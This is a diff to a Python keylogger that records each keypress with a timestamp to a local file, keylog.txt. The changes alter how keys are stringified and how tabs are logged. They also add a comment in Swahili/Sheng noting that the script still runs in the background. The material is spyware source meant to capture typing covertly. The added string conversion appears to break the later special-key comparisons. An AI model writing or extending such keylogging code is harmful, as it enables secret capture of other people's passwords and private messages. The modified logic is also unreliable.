@@ -3,7 +3,7 @@ import datetime
 
 def key_pressed(key):
     timestamp = datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-
+    key = str(key).replace("'", "")
     with open("keylog.txt", "a") as f:
         f.write(f'[{timestamp}] ')
         try:
@@ -16,7 +16,7 @@ def key_pressed(key):
             elif key == keyboard.Key.backspace:
                 f.write("[BACKSPACE]")
             elif key == keyboard.Key.tab:
-                f.write("[TAB]")
+                f.write("   ")
             elif key == keyboard.Key.esc:
                 f.write("[ESC]\n")
                 return False  # Stop the listener
@@ -60,3 +60,4 @@ if __name__ == "__main__":
 #             f.write(self.log)
 #         return self.log
 
+#bado inarun kwa background walai   
